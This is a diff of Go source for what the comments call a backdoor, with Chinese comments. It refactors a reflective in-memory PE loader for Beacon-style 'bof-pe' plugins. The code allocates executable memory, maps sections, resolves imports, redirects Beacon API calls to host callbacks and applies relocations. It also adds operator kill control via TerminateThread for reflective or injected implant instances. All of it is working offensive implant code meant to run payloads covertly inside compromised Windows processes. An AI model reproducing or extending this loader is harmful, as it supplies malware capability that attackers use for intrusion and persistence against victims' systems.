@@ -1213,30 +1213,53 @@ func freeMemory(addr uintptr) {
 	_ = call3(procVirtualFree, addr, 0, 0x8000 /* MEM_RELEASE */)
 }
 
-// runPEPlugin 在进程内映射并调用 bof-pe 导出的入口。
-func runPEPlugin(img []byte, entry string, args []byte) (string, error) {
-	if err := bof.CheckPEHeader(img, entry); err != nil {
-		return "", fmt.Errorf("PE 校验失败：%w", err)
+// mappedPE 是已经映射并修复完毕、可以直接调用入口的 bof-pe 映像。
+type mappedPE struct {
+	// entryAddr 是入口导出在本进程内存里的绝对地址。
+	entryAddr uintptr
+	// argsAddr 是参数区地址（映像末尾之后）。
+	argsAddr uintptr
+	// base / total 是 VirtualAlloc 分配出来的映像区；由 runNative /
+	// runNativeKillable 在插件结束后回收（超时/被 kill 时保留，避免仍在运行的
+	// 线程踩到已释放的内存）。
+	base  uintptr
+	total uintptr
+}
+
+// mapPEPlugin 校验并映射 bof-pe 映像：拷贝头与节、填充导入表、做基址重定位、
+// 覆写 Beacon API 导出占位。
+//
+// 调用方负责把返回的 base 交给 runNative / runNativeKillable 回收；失败路径在
+// 本函数内释放内存。这里不设置 activeHost：映射阶段不会回调宿主（插件入口尚未
+// 执行），由调用方在进入 runNative* 时设置/清理。
+func mapPEPlugin(img []byte, entryName string, args []byte, h *beaconHost) (mappedPE, error) {
+	if err := bof.CheckPEHeader(img, entryName); err != nil {
+		return mappedPE{}, fmt.Errorf("PE 校验失败：%w", err)
 	}
 	f, err := bof.ParsePE(img)
 	if err != nil {
-		return "", fmt.Errorf("PE 解析失败：%w", err)
+		return mappedPE{}, fmt.Errorf("PE 解析失败：%w", err)
 	}
-	entryRVA, ok := f.ExportFuncs[entry]
+	entryRVA, ok := f.ExportFuncs[entryName]
 	if !ok {
-		return "", fmt.Errorf("PE 导出表不含入口 %q", entry)
+		return mappedPE{}, fmt.Errorf("PE 导出表不含入口 %q", entryName)
 	}
 	// EXE 形态的映像通常依赖 CRT/TLS 启动（__getmainargs / _initterm / TLS 回调）。
 	// 本后门不做 CRT 初始化，直接调导出会让插件在未初始化的全局上崩溃——那样的
 	// 崩溃在进程内无法恢复，会带走整个后门。所以这里先做一次预检：只有「不依赖
 	// CRT 启动符号的 EXE」与 DLL 形态才允许继续。
 	if err := checkCRTDependency(f); err != nil {
-		return "", err
+		return mappedPE{}, err
 	}
 	total := uintptr(f.SizeOfImage) + uintptr(len(args)) + 64
 	base, err := virtualAlloc(total)
 	if err != nil {
-		return "", err
+		return mappedPE{}, err
+	}
+	// 失败路径统一释放映像；成功返回后由 runNative / runNativeKillable 接管回收。
+	fail := func(err error) (mappedPE, error) {
+		freeMemory(base)
+		return mappedPE{}, err
 	}
 	mem := winMemory{base: base, size: total}
 
@@ -1258,17 +1281,13 @@ func runPEPlugin(img []byte, entry string, args []byte) (string, error) {
 		mem.Write(base+uintptr(s.VirtualAddress), raw)
 	}
 
-	h := newBeaconHost()
-	activeHost.Store(h)
-	defer activeHost.Store(nil)
 	r := newResolver(h)
 
 	// 2) 填充导入表：Beacon API 直接指向宿主回调（等价于「导出占位覆写」），
 	//    其余按 DLL 走 LoadLibrary/GetProcAddress。
 	imports, err := f.Imports()
 	if err != nil {
-		freeMemory(base)
-		return "", fmt.Errorf("解析导入表失败：%w", err)
+		return fail(fmt.Errorf("解析导入表失败：%w", err))
 	}
 	for _, imp := range imports {
 		for _, fn := range imp.Functions {
@@ -1288,8 +1307,7 @@ func runPEPlugin(img []byte, entry string, args []byte) (string, error) {
 				addr, err = r.proc(imp.DLL, fn.Name)
 			}
 			if err != nil {
-				freeMemory(base)
-				return "", fmt.Errorf("导入 %s!%s 失败：%w", imp.DLL, fn.Name, err)
+				return fail(fmt.Errorf("导入 %s!%s 失败：%w", imp.DLL, fn.Name, err))
 			}
 			var slot [8]byte
 			binary.LittleEndian.PutUint64(slot[:], uint64(addr))
@@ -1300,8 +1318,7 @@ func runPEPlugin(img []byte, entry string, args []byte) (string, error) {
 	// 3) 基址重定位：只处理 x64 的 DIR64（类型 10）。
 	blocks, err := f.RelocBlocks()
 	if err != nil {
-		freeMemory(base)
-		return "", fmt.Errorf("解析重定位表失败：%w", err)
+		return fail(fmt.Errorf("解析重定位表失败：%w", err))
 	}
 	delta := int64(base) - int64(f.ImageBase)
 	if delta != 0 {
@@ -1330,9 +1347,69 @@ func runPEPlugin(img []byte, entry string, args []byte) (string, error) {
 	if len(args) > 0 {
 		mem.Write(argsAddr, args)
 	}
-	out, _, err := runNative(base+uintptr(entryRVA), argsAddr, uintptr(len(args)), h, base, total)
+	return mappedPE{
+		entryAddr: base + uintptr(entryRVA),
+		argsAddr:  argsAddr,
+		base:      base,
+		total:     total,
+	}, nil
+}
+
+// runPEPlugin 在进程内映射并调用 bof-pe 导出的入口。
+//
+// 该路径用于 PE 插件子进程隔离（-run-plugin=pe）：调用发生在一次性的子进程里，
+// 不需要 0xAB 登记/终止治理；反射/注入实例回退进程内执行时走
+// runPEPluginRegistered。
+func runPEPlugin(img []byte, entry string, args []byte) (string, error) {
+	h := newBeaconHost()
+	// activeHost 覆盖映射+执行窗口：正常映射期不会回调宿主，但保持与原实现一致；
+	// runNative 执行结束（或超时返回）后清空。
+	activeHost.Store(h)
+	defer activeHost.Store(nil)
+
+	m, err := mapPEPlugin(img, entry, args, h)
 	if err != nil {
 		return "", err
+	}
+	out, _, err := runNative(m.entryAddr, m.argsAddr, uintptr(len(args)), h, m.base, m.total)
+	if err != nil {
+		return "", err
+	}
+	return out, nil
+}
+
+// runPEPluginRegistered 是 runPEPlugin 的 0xAB 治理版本（反射/注入实例回退用）。
+//
+// 与 runBOFPluginRegistered 对齐：
+//   - 输出缓冲接到登记表（list 报已收集字节数；kill 后可回带终止前输出）；
+//   - 入口执行阶段登记线程句柄为终止动作（0xAB kill 走 TerminateThread，并由
+//     kill 侧释放单会话位）；
+//   - 与 BOF 共用 pluginSlot 单会话位；超时后阶段转 async 并保留镜像/会话位，
+//     kill 会如实回报「无法终止」（与 BOF 超时语义一致）。
+//
+// 已知限制（进程内执行的固有代价，操作员需知悉）：
+//   - 插件原生崩溃若未被 Go 运行时转成可 recover 的 panic（例如坏栈/挂死/异常
+//     路径），可能带走宿主进程；独立 exe 因此仍优先走子进程隔离；
+//   - TerminateThread 是尽力而为：被杀线程持有的锁不会释放，若插件正持有堆锁/
+//     加载器锁，宿主之后可能死锁（与 BOF kill 同一限制）；
+//   - 超时后没有可终止的入口线程句柄（插件可能自建线程仍在跑），kill 报告
+//     「无法终止」而不是谎称已终止。
+func runPEPluginRegistered(entry *pluginEntry, entryName string, args, img []byte) (string, error) {
+	h := newBeaconHost()
+	registry := entry.registry
+	registry.SetOutput(entry, bofOutputAdapter{out: h.out})
+	defer registry.SetOutput(entry, nil)
+
+	m, err := mapPEPlugin(img, entryName, args, h)
+	if err != nil {
+		return "", err
+	}
+	out, stillRunning, err := runNativeKillable(entry, m.entryAddr, m.argsAddr, uintptr(len(args)), h, m.base, m.total)
+	if err != nil {
+		return "", err
+	}
+	if stillRunning {
+		return out, nil
 	}
 	return out, nil
 }
